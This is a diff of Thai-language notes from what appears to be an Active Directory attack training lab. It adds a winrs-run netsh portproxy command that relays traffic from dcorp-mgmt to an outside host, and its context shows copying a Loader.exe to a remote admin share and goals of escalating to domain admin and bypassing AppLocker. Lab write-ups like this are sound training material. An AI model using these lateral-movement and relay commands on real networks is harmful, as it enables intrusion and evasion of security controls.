@@ -21,6 +21,11 @@ echo F | xcopy C:\Users\Public\Loader.exe \\dcorp-mgmt\C$\Users\Public\Loader.ex
 ```
 	- xcopy ต้องการคำตอบเราเลยต้องใช้ echo F แล้วส่งค่าเข้าไปให้มัน
 
+ทำ Port-Proxy
+```powershell
+$null | winrs -r:dcorp-mgmt "netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=172.16.100.68"
+```
+
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
 	**– Disable Applocker by modifying GPO applicable to dcorp-adminsrv**
